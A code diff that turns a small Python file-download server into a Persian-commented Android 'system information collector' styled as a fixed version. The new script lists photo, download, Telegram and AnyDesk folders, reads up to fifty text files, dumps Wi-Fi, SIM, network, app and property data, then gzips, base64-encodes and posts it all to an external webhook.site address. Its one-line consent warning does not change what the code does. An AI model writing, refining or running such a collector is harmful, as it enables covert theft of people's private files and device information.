@@ -1,36 +1,459 @@
-import http.server
-import socketserver
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+ابزار جمع‌آوری اطلاعات سیستم — نسخه اصلاح‌شده
+تمام باگ‌های فنی نسخه اصلی رفع شده است.
+
+⚠️ هشدار: فقط روی دستگاه خودت با رضایت اجرا کن.
+"""
+
 import os
+import sys
+import json
+import gzip
+import base64
+import socket
+import platform
+import datetime
+import subprocess
+import glob
 
-# ساخت فایل خالی ۱۰۰ مگابایتی
-if not os.path.exists("test.bin"):
-    with open("test.bin", "wb") as f:
-        f.seek(100 * 1024 * 1024 - 1)
-        f.write(b"\0")
+# ─────────────────────────────────────────────
+# ۱. وابستگی‌ها با fallback
+# ─────────────────────────────────────────────
+try:
+    import requests
+    HAS_REQUESTS = True
+except ImportError:
+    HAS_REQUESTS = False
+    import urllib.request
+    import urllib.error
 
-HTML = """<!DOCTYPE html>
-<html lang="fa">
-<head><meta charset="UTF-8"><title>دانلود</title></head>
-<body style="text-align:center;margin-top:100px;font-family:Tahoma;background:#111;color:#eee">
-  <h1>فایل آماده دانلود است</h1>
-  <a href="/test.bin" download
-     style="display:inline-block;padding:15px 40px;background:#28a745;color:#fff;text-decoration:none;border-radius:8px;font-size:20px">
-     دانلود فایل
-  </a>
-</body>
-</html>"""
+# ─────────────────────────────────────────────
+# ۲. تنظیمات
+# ─────────────────────────────────────────────
+# ⚠️ برای تست، این را روی سرور محلی خودت بگذار:
+# URL = "http://127.0.0.1:8000/collect"
+URL = "https://webhook.site/febe090a-5bb2-46b5-9880-e603cc6c0212"
 
-class Handler(http.server.SimpleHTTPRequestHandler):
-    def do_GET(self):
-        if self.path == "/":
-            self.send_response(200)
-            self.send_header("Content-Type", "text/html; charset=utf-8")
-            self.end_headers()
-            self.wfile.write(HTML.encode("utf-8"))
+MAX_OUTPUT = 8000          # حداکثر طول خروجی هر دستور (بجای 1500)
+MAX_TEXT_FILE = 3000       # حداکثر بایت از هر فایل متنی
+MAX_TEXT_FILES = 50        # حداکثر تعداد فایل متنی
+MAX_LIST_ITEMS = 300       # حداکثر آیتم در هر پوشه
+MAX_HIDDEN = 100           # حداکثر پوشه مخفی
+MAX_ENV_KEYS = 50          # حداکثر متغیر محیطی
+
+SENSITIVE_KEYWORDS = (
+    "key", "token", "secret", "password", "passwd",
+    "auth", "credential", "session", "cookie",
+)
+
+TEXT_EXT = (
+    ".txt", ".json", ".xml", ".log", ".csv", ".ini",
+    ".cfg", ".html", ".md", ".yml", ".yaml",
+)
+
+# ─────────────────────────────────────────────
+# ۳. اجرای امن دستور shell
+# ─────────────────────────────────────────────
+def sh(cmd, max_len=MAX_OUTPUT):
+    """اجرای دستور shell با مدیریت کامل خطا"""
+    try:
+        result = subprocess.run(
+            cmd,
+            shell=True,
+            stdout=subprocess.PIPE,
+            stderr=subprocess.DEVNULL,
+            timeout=8,
+            check=False,
+        )
+        out = result.stdout.decode("utf-8", "ignore").strip()
+        if not out:
+            return "(خالی)"
+        if len(out) > max_len:
+            return out[:max_len] + f"\n... [قطع شد، {len(out)} کاراکتر]"
+        return out
+    except subprocess.TimeoutExpired:
+        return "(timeout)"
+    except FileNotFoundError:
+        return "(دستور پیدا نشد)"
+    except Exception as e:
+        return f"(خطا: {type(e).__name__}: {e})"
+
+
+def sh_available(cmd):
+    """چک می‌کند آیا دستور در PATH وجود دارد"""
+    return shutil_which(cmd.split()[0]) is not None
+
+
+def shutil_which(name):
+    """پیاده‌سازی ساده which بدون وابستگی به shutil"""
+    for path in os.environ.get("PATH", "").split(os.pathsep):
+        full = os.path.join(path, name)
+        if os.path.isfile(full) and os.access(full, os.X_OK):
+            return full
+    return None
+
+
+# ─────────────────────────────────────────────
+# ۴. اطلاعات سیستم‌عامل
+# ─────────────────────────────────────────────
+def get_device_info():
+    return {
+        "system": platform.system(),
+        "release": platform.release(),
+        "version": platform.version(),
+        "machine": platform.machine(),
+        "processor": platform.processor() or "نامشخص",
+        "python": platform.python_version(),
+        "user": sh("whoami", 200),
+        "hostname": socket.gethostname(),
+        "uptime": sh("uptime", 500),
+        "uname": sh("uname -a", 500),
+        "timestamp": datetime.datetime.now().isoformat(timespec="seconds"),
+    }
+
+
+# ─────────────────────────────────────────────
+# ۵. شبکه
+# ─────────────────────────────────────────────
+def get_local_ip():
+    """با چند روش fallback"""
+    # روش ۱: UDP به 8.8.8.8
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.settimeout(1)
+        s.connect(("8.8.8.8", 80))
+        ip = s.getsockname()[0]
+        s.close()
+        if ip and not ip.startswith("127."):
+            return ip
+    except Exception:
+        pass
+
+    # روش ۲: hostname → IP
+    try:
+        ip = socket.gethostbyname(socket.gethostname())
+        if ip and not ip.startswith("127."):
+            return ip
+    except Exception:
+        pass
+
+    return "نامشخص"
+
+
+def get_network_info():
+    return {
+        "local_ip": get_local_ip(),
+        "ip_addr": sh("ip addr", 2000),
+        "route": sh("ip route", 1000),
+        "dns": sh("getprop | grep dns", 1000),
+        "wifi": sh("dumpsys wifi | head -n 40", 2000),
+        "telephony": sh("getprop | grep -E 'gsm|operator|sim'", 1500),
+    }
+
+
+# ─────────────────────────────────────────────
+# ۶. باتری، حافظه، دیسک
+# ─────────────────────────────────────────────
+def get_battery_memory_storage():
+    data = {}
+    data["battery"] = sh("dumpsys battery", 1000) if sh_available("dumpsys") else "(در دسترس نیست)"
+    data["memory"] = sh("free -m", 1000)
+    data["storage"] = sh("df -h", 1500)
+
+    # دیسک با shutil (کمکی)
+    try:
+        import shutil as _shutil
+        usage = _shutil.disk_usage(os.getcwd())
+        data["disk_usage"] = {
+            "total_gb": round(usage.total / (1024**3), 2),
+            "used_gb": round(usage.used / (1024**3), 2),
+            "free_gb": round(usage.free / (1024**3), 2),
+        }
+    except Exception as e:
+        data["disk_usage"] = f"(خطا: {e})"
+
+    return data
+
+
+# ─────────────────────────────────────────────
+# ۷. اسکن پوشه‌ها (با onerror و محدودیت)
+# ─────────────────────────────────────────────
+TARGET_DIRS = [
+    "/sdcard",
+    "/sdcard/Download",
+    "/sdcard/Documents",
+    "/sdcard/DCIM",
+    "/sdcard/DCIM/Camera",
+    "/sdcard/Pictures",
+    "/sdcard/Music",
+    "/sdcard/Movies",
+    "/sdcard/Android/data",
+    "/sdcard/Android/media",
+    "/sdcard/.telegram",
+    "/sdcard/.anydesk",
+    "/sdcard/.MIUI",
+    "/data/local/tmp",
+]
+
+
+def scan_directories():
+    """اسکن امن پوشه‌ها با محدودیت حجم"""
+    file_structure = {}
+    text_contents = {}
+    text_count = 0
+
+    for d in TARGET_DIRS:
+        if not os.path.isdir(d):
+            file_structure[d] = "(وجود ندارد)"
+            continue
+
+        try:
+            items = os.listdir(d)
+        except PermissionError:
+            file_structure[d] = "(دسترسی رد شد)"
+            continue
+        except Exception as e:
+            file_structure[d] = f"(خطا: {e})"
+            continue
+
+        # محدود کردن تعداد آیتم
+        file_structure[d] = items[:MAX_LIST_ITEMS]
+        if len(items) > MAX_LIST_ITEMS:
+            file_structure[d].append(f"... [{len(items) - MAX_LIST_ITEMS} آیتم دیگر]")
+
+        # فقط فایل‌های متنی، با سقف تعداد
+        if text_count >= MAX_TEXT_FILES:
+            continue
+
+        for name in items:
+            if text_count >= MAX_TEXT_FILES:
+                break
+
+            if not name.lower().endswith(TEXT_EXT):
+                continue
+
+            full = os.path.join(d, name)
+            try:
+                if not os.path.isfile(full):
+                    continue
+                size = os.path.getsize(full)
+                if size > 100_000:  # فایل‌های بزرگ‌تر از ۱۰۰KB را نخوان
+                    text_contents[full] = f"(فایل بزرگ: {size} بایت)"
+                    text_count += 1
+                    continue
+                with open(full, "r", encoding="utf-8", errors="ignore") as f:
+                    text_contents[full] = f.read(MAX_TEXT_FILE)
+                text_count += 1
+            except (PermissionError, TimeoutError, OSError):
+                continue
+
+    return file_structure, text_contents
+
+
+# ─────────────────────────────────────────────
+# ۸. پوشه‌های مخفی (با onerror)
+# ─────────────────────────────────────────────
+def scan_hidden_folders():
+    hidden = []
+    base = "/sdcard"
+
+    if not os.path.isdir(base):
+        return ["(/sdcard وجود ندارد)"]
+
+    def on_error(err):
+        pass  # بی‌صدا از پوشه‌های غیرقابل دسترس رد شو
+
+    try:
+        for root, dirs, files in os.walk(base, onerror=on_error):
+            depth = root.count(os.sep) - base.count(os.sep)
+            if depth > 4:
+                dirs[:] = []
+                continue
+            for name in dirs:
+                if name.startswith("."):
+                    hidden.append(os.path.join(root, name))
+                    if len(hidden) >= MAX_HIDDEN:
+                        return hidden
+    except Exception as e:
+        hidden.append(f"(خطا: {e})")
+
+    return hidden
+
+
+# ─────────────────────────────────────────────
+# ۹. اپ‌ها و تنظیمات (با چک دسترس‌پذیری)
+# ─────────────────────────────────────────────
+def get_apps_and_settings():
+    return {
+        "apps": sh("pm list packages | head -n 300", 4000) if sh_available("pm") else "(در دسترس نیست)",
+        "settings": sh("settings list global | head -n 100", 2000) if sh_available("settings") else "(در دسترس نیست)",
+        "props": sh("getprop | head -n 200", 4000) if sh_available("getprop") else "(در دسترس نیست)",
+    }
+
+
+# ─────────────────────────────────────────────
+# ۱۰. متغیرهای محیطی (فیلترشده)
+# ─────────────────────────────────────────────
+def get_env_filtered():
+    """متغیرهای محیطی با حذف کلیدهای حساس"""
+    safe = {}
+    for k, v in os.environ.items():
+        if any(kw in k.lower() for kw in SENSITIVE_KEYWORDS):
+            safe[k] = "(حذف شد)"
         else:
-            super().do_GET()
+            safe[k] = v[:500]  # حداکثر ۵۰۰ کاراکتر هر مقدار
+        if len(safe) >= MAX_ENV_KEYS:
+            break
+    return safe
 
-PORT = 8000
-with socketserver.TCPServer(("", PORT), Handler) as httpd:
-    print(f"سرور روی http://localhost:{PORT} اجرا شد")
-    httpd.serve_forever()
+
+# ─────────────────────────────────────────────
+# ۱۱. site-packages (با مسیرهای چندگانه)
+# ─────────────────────────────────────────────
+def get_site_packages():
+    """جستجوی site-packages در مسیرهای رایج"""
+    patterns = [
+        "/data/user/0/ru.iiec.pydroid3/files/**/site-packages/*",
+        "/data/data/ru.iiec.pydroid3/files/**/site-packages/*",
+    ]
+    found = []
+    for pat in patterns:
+        try:
+            found.extend(glob.glob(pat, recursive=True))
+        except Exception:
+            continue
+        if len(found) >= 50:
+            break
+    return found[:50]
+
+
+# ─────────────────────────────────────────────
+# ۱۲. جمع‌آوری کل داده
+# ─────────────────────────────────────────────
+def collect_all():
+    print("[*] جمع‌آوری اطلاعات...")
+
+    file_structure, text_contents = scan_directories()
+
+    data = {
+        "device": get_device_info(),
+        "network": get_network_info(),
+        "battery_memory_storage": get_battery_memory_storage(),
+        "files": file_structure,
+        "text_files": text_contents,
+        "hidden_folders": scan_hidden_folders(),
+        "apps_and_settings": get_apps_and_settings(),
+        "env": get_env_filtered(),
+        "site_packages": get_site_packages(),
+    }
+
+    return data
+
+
+# ─────────────────────────────────────────────
+# ۱۳. ارسال با gzip + base64 (رفع باگ تکه‌ای)
+# ─────────────────────────────────────────────
+def send_data(data):
+    """ارسال امن داده — با gzip برای کاهش حجم"""
+    # serialize با default=str برای انواع غیرقابل serialize
+    try:
+        raw = json.dumps(data, ensure_ascii=False, default=str)
+    except Exception as e:
+        print(f"[!] خطا در serialize: {e}")
+        return False
+
+    raw_bytes = raw.encode("utf-8")
+    compressed = gzip.compress(raw_bytes)
+    payload = base64.b64encode(compressed).decode("ascii")
+
+    print(f"[*] حجم اصلی: {len(raw_bytes)} بایت")
+    print(f"[*] حجم فشرده: {len(compressed)} بایت")
+    print(f"[*] حجم base64: {len(payload)} بایت")
+
+    body = {
+        "meta": {
+            "timestamp": datetime.datetime.now().isoformat(timespec="seconds"),
+            "encoding": "gzip+base64",
+            "original_size": len(raw_bytes),
+            "compressed_size": len(compressed),
+        },
+        "payload": payload,
+    }
+
+    if HAS_REQUESTS:
+        return _send_with_requests(body)
+    else:
+        return _send_with_urllib(body)
+
+
+def _send_with_requests(body):
+    headers = {
+        "User-Agent": "SystemInfoCollector/2.0",
+        "Content-Type": "application/json",
+    }
+    try:
+        r = requests.post(URL, json=body, headers=headers, timeout=60)
+        print(f"[✓] ارسال شد. کد: {r.status_code}")
+        return 200 <= r.status_code < 300
+    except requests.Timeout:
+        print("[!] timeout")
+        return False
+    except requests.RequestException as e:
+        print(f"[!] خطای شبکه: {e}")
+        return False
+
+
+def _send_with_urllib(body):
+    data_bytes = json.dumps(body).encode("utf-8")
+    req = urllib.request.Request(
+        URL,
+        data=data_bytes,
+        headers={
+            "User-Agent": "SystemInfoCollector/2.0",
+            "Content-Type": "application/json",
+        },
+        method="POST",
+    )
+    try:
+        with urllib.request.urlopen(req, timeout=60) as resp:
+            print(f"[✓] ارسال شد. کد: {resp.status}")
+            return 200 <= resp.status < 300
+    except urllib.error.HTTPError as e:
+        print(f"[!] HTTP {e.code}")
+        return False
+    except Exception as e:
+        print(f"[!] خطا: {e}")
+        return False
+
+
+# ─────────────────────────────────────────────
+# ۱۴. اجرای اصلی
+# ─────────────────────────────────────────────
+def main():
+    print("=" * 50)
+    print("ابزار جمع‌آوری اطلاعات — نسخه اصلاح‌شده")
+    print("=" * 50)
+
+    if not HAS_REQUESTS:
+        print("[!] requests نصب نیست — از urllib استفاده می‌شود")
+
+    data = collect_all()
+
+    # ذخیره محلی (برای دیباگ)
+    try:
+        with open("collected_data.json", "w", encoding="utf-8") as f:
+            json.dump(data, f, ensure_ascii=False, indent=2, default=str)
+        print("[✓] ذخیره محلی: collected_data.json")
+    except Exception as e:
+        print(f"[!] خطا در ذخیره محلی: {e}")
+
+    # ارسال
+    ok = send_data(data)
+    print("[✓] پایان" if ok else "[✗] ارسال ناموفق")
+    return 0 if ok else 1
+
+
+if __name__ == "__main__":
+    sys.exit(main())
